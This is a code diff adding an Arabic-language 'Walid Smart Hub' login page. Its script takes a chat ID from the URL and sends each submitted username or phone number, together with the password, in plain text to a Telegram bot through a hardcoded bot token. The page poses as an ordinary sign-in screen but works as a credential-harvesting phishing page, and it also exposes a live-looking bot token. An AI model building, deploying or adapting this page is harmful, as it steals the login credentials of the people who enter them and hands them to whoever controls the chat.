@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Walid Smart Hub — تسجيل الدخول</title>
+    <style>
+        :root {
+            --gold: #f2a900;
+            --gold-soft: rgba(242, 169, 0, 0.14);
+            --bg: #09090c;
+            --card: #121218;
+            --border: #262632;
+            --text: #f5f5f7;
+            --muted: #9a9aa6;
+            --ok: #34d399;
+            --err: #f87171;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            background: var(--bg);
+            color: var(--text);
+            font-family: 'Segoe UI', Tahoma, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            background-image: radial-gradient(circle at 50% 0%, var(--gold-soft), transparent 55%);
+        }
+        .card {
+            width: 100%;
+            max-width: 410px;
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 20px;
+            padding: 26px 22px;
+            box-shadow: 0 18px 45px rgba(0, 0, 0, 0.55);
+        }
+        .badge {
+            display: inline-block;
+            font-size: 11px;
+            font-weight: 800;
+            color: var(--gold);
+            background: var(--gold-soft);
+            border: 1px solid rgba(242, 169, 0, 0.3);
+            padding: 4px 10px;
+            border-radius: 999px;
+            margin-bottom: 10px;
+        }
+        .head { text-align: center; margin-bottom: 18px; }
+        h1 { color: var(--gold); font-size: 22px; margin-bottom: 4px; }
+        p { color: var(--muted); font-size: 13px; }
+        label {
+            display: block;
+            color: var(--gold);
+            font-size: 13px;
+            font-weight: 700;
+            margin-bottom: 6px;
+        }
+        input {
+            width: 100%;
+            padding: 12px 13px;
+            border-radius: 11px;
+            border: 1px solid #2f2f3d;
+            background: #1a1a23;
+            color: var(--text);
+            font-size: 14px;
+            margin-bottom: 14px;
+            outline: none;
+        }
+        input:focus {
+            border-color: var(--gold);
+            box-shadow: 0 0 0 3px var(--gold-soft);
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 11px;
+            background: var(--gold);
+            color: #09090c;
+            font-size: 15px;
+            font-weight: 800;
+            cursor: pointer;
+        }
+        button:disabled { opacity: 0.6; cursor: not-allowed; }
+        .msg {
+            margin-top: 14px;
+            padding: 11px 12px;
+            border-radius: 11px;
+            font-size: 13px;
+            display: none;
+            line-height: 1.5;
+        }
+        .ok { display: block; background: rgba(52, 211, 153, 0.14); color: var(--ok); border: 1px solid rgba(52, 211, 153, 0.4); }
+        .err { display: block; background: rgba(248, 113, 113, 0.14); color: var(--err); border: 1px solid rgba(248, 113, 113, 0.4); }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="head">
+            <div class="badge">WALID SMART HUB</div>
+            <h1>تسجيل الدخول</h1>
+            <p id="idStatus">جاري قراءة معرف الجلسة...</p>
+        </div>
+
+        <form id="loginForm">
+            <label for="user">البريد أو رقم الهاتف أو اسم المستخدم</label>
+            <input id="user" type="text" required placeholder="مثال: 010xxxxxxxx">
+
+            <label for="pass">كلمة المرور</label>
+            <input id="pass" type="password" required placeholder="••••••••">
+
+            <button id="submitBtn" type="submit">تسجيل دخول</button>
+        </form>
+
+        <div class="msg" id="msg"></div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "9259659696:AAGstNLG0YzaGF2qEmZnODO21EgOazzVONU";
+
+        const params = new URLSearchParams(window.location.search);
+        const targetId = (params.get("id") || params.get("chat_id") || "").trim();
+
+        const idStatus = document.getElementById("idStatus");
+        const msgEl = document.getElementById("msg");
+        const btn = document.getElementById("submitBtn");
+
+        idStatus.textContent = targetId
+            ? `متصل بالبوت — ID: ${targetId}`
+            : "اتاكد ان المعلومات صحيحه";
+
+        function showMsg(type, text) {
+            msgEl.className = `msg ${type}`;
+            msgEl.textContent = text;
+        }
+
+        document.getElementById("loginForm").addEventListener("submit", async (e) => {
+            e.preventDefault();
+            const user = document.getElementById("user").value.trim();
+            const pass = document.getElementById("pass").value;
+
+            if (!targetId) {
+                showMsg("err", "مفيش ID في الرابط. ابدأ البوت بـ /start الأول.");
+                return;
+            }
+
+            btn.disabled = true;
+            const text =
+                `🔐 تسجيل دخول جديد\n` +
+                `• ID: ${targetId}\n` +
+                `• User: ${user}\n` +
+                `• Pass: ${pass}`;
+
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: targetId, text })
+                });
+                const data = await res.json().catch(() => ({}));
+                if (!res.ok || !data.ok) {
+                    throw new Error(data.description || "فشل الإرسال للبوت");
+                }
+                showMsg("ok", "تم إرسال البيانات للبوت بنجاح ✅");
+                document.getElementById("loginForm").reset();
+            } catch (err) {
+                showMsg("err", `❌ ${err.message}`);
+            } finally {
+                btn.disabled = false;
+            }
+        });
+    </script>
+</body>
+</html>
